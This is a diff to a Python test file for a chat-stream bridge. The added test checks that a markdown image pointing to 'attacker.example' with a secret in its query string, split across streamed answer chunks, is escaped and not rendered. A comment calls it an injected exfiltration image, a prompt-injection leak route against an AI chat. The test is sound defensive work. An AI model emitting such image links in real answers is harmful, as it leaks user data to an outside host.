@@ -10,6 +10,8 @@ from app.core.config import settings
 from app.schemas.chat import (
     ChatStreamDeltaEvent,
     ChatStreamDoneEvent,
+    ChatStreamSourcesEvent,
+    ChatStreamStatusEvent,
     ChatStreamTraceEvent,
     ChatTrace,
 )
@@ -54,6 +56,30 @@ def test_forwards_trace_then_events_and_sets_cancel_on_completion():
     events = list(bridge.events())
     assert [event.type for event in events] == ['trace', 'delta', 'done']
     assert bridge.cancel.is_set()
+
+
+_ARTIFACT = '/api/v1/portal/releases/3f2a9c1e-7b4d-4e8a-9c2f-1a2b3c4d5e6f/artifacts/a.png'
+
+
+def test_answer_deltas_carry_no_external_image_even_when_split_across_deltas():
+    # An injected exfiltration image split over deltas (and around a
+    # status event) never reaches the client as an image; a release-artifact
+    # image does, host-less.
+    bridge = _bridge([
+        _trace_event(),
+        ChatStreamDeltaEvent(text='Siehe ![x'), ChatStreamDeltaEvent(text='](https://attacker.example/?d=geheim'),
+        ChatStreamStatusEvent(stage='answering', message='Antwort'),
+        ChatStreamDeltaEvent(text=') und ![d](https://ingest.example' + _ARTIFACT[:20]),
+        ChatStreamDeltaEvent(text=_ARTIFACT[20:] + ') !'),
+        {'branch': 'knowledge'}, ChatStreamSourcesEvent(sources=[]), ChatStreamDoneEvent(),
+    ])
+    bridge.start()
+    bridge.wait_for_trace()
+    events = list(bridge.events())
+    answer = ''.join(event.text for event in events if event.type == 'delta')
+    assert answer == f'Siehe &#33;[x](https://attacker.example/?d=geheim) und ![d]({_ARTIFACT}) !'
+    types = [event.type for event in events]
+    assert types.index('sources') > max(i for i, kind in enumerate(types) if kind == 'delta')
 
 
 def test_pre_trace_exception_is_reraised_unwrapped_on_the_caller():
